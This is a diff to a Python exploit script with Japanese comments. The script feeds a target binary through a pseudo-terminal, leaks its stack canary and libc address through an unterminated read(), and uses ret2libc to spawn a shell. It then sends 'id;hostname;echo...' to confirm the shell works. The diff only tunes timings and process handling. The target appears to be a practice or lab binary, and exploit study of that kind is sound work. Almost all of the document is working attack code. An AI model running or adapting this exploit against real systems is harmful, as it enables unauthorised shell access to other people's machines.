@@ -45,17 +45,17 @@ PTY_READ_BAD = frozenset(b"\n\x04")
 def _send_chunk(master_fd, data):
     """canonical PTY に data を送り、Ctrl-D で read(2) に引き渡してから 1 行読む。"""
     os.write(master_fd, data)
-    time.sleep(0.1)
+    time.sleep(0.05)
     os.write(master_fd, b"\x04")  # VEOF: 溜まった data を read に渡す(EOF にはならない)
-    time.sleep(0.1)
-    return read_for(master_fd).split(b"\n")[0]
+    time.sleep(0.05)
+    return read_for(master_fd, 0.25).split(b"\n")[0]
 
 
 def attempt(libc):
     """read() の非 NUL 終端で canary と libc 戻り先を漏らし ret2libc でシェル起動を試みる。"""
     master_fd, slave_fd = pty.openpty()
     set_tty_canonical(slave_fd)   # ^D を EOF として使う（raw だと read が 0 を返さない）
-    p = subprocess.Popen(argv(BIN), stdin=slave_fd, stdout=slave_fd, stderr=slave_fd, close_fds=True)
+    p = subprocess.Popen(argv(BIN), stdin=slave_fd, stdout=slave_fd, stderr=slave_fd, close_fds=True, start_new_session=True)
     # 親は slave を持たない。持ち続けると子が死んでも master に EOF/EIO が来ず、
     # read_for が自分のタイムアウトまで待ってしまう（実測: 子の死後 180 秒 blocked）。
     os.close(slave_fd)
@@ -99,18 +99,18 @@ def attempt(libc):
             return None, "badchars(retry)"
 
         os.write(master_fd, payload)
-        time.sleep(0.1)
+        time.sleep(0.05)
         os.write(master_fd, b"\x04")      # payload を read に渡す（echo は canary LSB=00 で停止）
-        time.sleep(0.1)
-        read_for(master_fd, 0.2)
+        time.sleep(0.05)
+        read_for(master_fd, 0.15)
         os.write(master_fd, b"\x04")      # 次の read を EOF に → ループ脱出 → main ret → ret2libc
-        time.sleep(0.3)
+        time.sleep(0.15)
 
         # 4) 対話シェル
         # ${IFS} で送る（題材の echo では "MARKER${IFS}OK" のままなので偽陽性にならない）
         os.write(master_fd, f"id;hostname;echo${{IFS}}{stage_marker(6)}${{IFS}}OK\n".encode())
-        time.sleep(0.4)
-        out = read_for(master_fd, 2.0)
+        time.sleep(0.1)
+        out = read_for(master_fd, 1.0, stop_on=b" OK\n")
 
         if f"{stage_marker(6)} OK".encode() in out or b"uid=" in out:
             return (libc.address, canary, out), None
